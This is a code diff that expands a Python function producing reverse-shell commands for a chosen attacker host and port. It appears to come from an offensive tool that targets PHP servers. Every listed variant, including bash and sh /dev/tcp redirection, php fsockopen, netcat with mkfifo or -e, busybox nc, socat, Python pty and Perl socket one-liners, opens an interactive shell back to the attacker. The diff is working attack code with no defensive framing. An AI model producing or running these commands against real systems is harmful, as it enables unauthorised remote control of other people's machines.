@@ -88,21 +88,42 @@ def backgrounded(command: str, os_hint: str = "") -> str:
 
 
 def reverse_shells(lhost: str, lport: int, os_hint: str = "") -> list:
-    """(name, command) variants, best first for the guessed OS."""
+    """(name, command) variants, best first for the guessed OS.
+
+    The set follows the revshells.com catalogue: the usual suspects in the
+    order they tend to exist on a real box, so `auto` finds a working one
+    fast.  The `php` variant is almost always available here — the target
+    runs PHP by definition.
+    """
     fifo = f"/tmp/.phpwn_{secrets.token_hex(4)}"
+    python_code = (
+        "import socket,os,pty;"
+        "s=socket.socket();"
+        f"s.connect((\"{lhost}\",{lport}));"
+        "[os.dup2(s.fileno(),fd) for fd in (0,1,2)];"
+        "pty.spawn(\"/bin/sh\")")
+    perl_code = (
+        "use Socket;"
+        f"$i=\"{lhost}\";$p={lport};"
+        "socket(S,PF_INET,SOCK_STREAM,getprotobyname(\"tcp\"));"
+        "if(connect(S,sockaddr_in($p,inet_aton($i)))){"
+        "open(STDIN,\">&S\");open(STDOUT,\">&S\");open(STDERR,\">&S\");"
+        "exec(\"/bin/sh -i\");};")
     unix = [
-        ("bash", f"bash -c 'bash -i >& /dev/tcp/{lhost}/{lport} 0>&1'"),
+        ("bash", f"bash -i >& /dev/tcp/{lhost}/{lport} 0>&1"),
+        ("sh", f"sh -i >& /dev/tcp/{lhost}/{lport} 0>&1"),
+        ("php", "php -r " + shlex.quote(
+            f"$sock=fsockopen(\"{lhost}\",{lport});"
+            "exec(\"/bin/sh -i <&3 >&3 2>&3\");")),
         ("nc-mkfifo",
          f"rm -f {fifo}; mkfifo {fifo} && cat {fifo} | sh -i 2>&1 | "
          f"nc {lhost} {lport} > {fifo}"),
         ("nc -e", f"nc -e /bin/sh {lhost} {lport}"),
-        ("python3", "python3 -c " + shlex.quote(
-            "import socket,os,pty;"
-            "s=socket.socket();"
-            f"s.connect((\"{lhost}\",{lport}));"
-            "[os.dup2(s.fileno(),fd) for fd in (0,1,2)];"
-            "pty.spawn(\"/bin/sh\")")),
-        ("sh", f"sh -i >& /dev/tcp/{lhost}/{lport} 0>&1"),
+        ("busybox-nc", f"busybox nc {lhost} {lport} -e /bin/sh"),
+        ("socat", f"socat TCP:{lhost}:{lport} EXEC:/bin/sh"),
+        ("python3", "python3 -c " + shlex.quote(python_code)),
+        ("python", "python -c " + shlex.quote(python_code)),
+        ("perl", "perl -e " + shlex.quote(perl_code)),
     ]
     windows = [
         ("powershell",
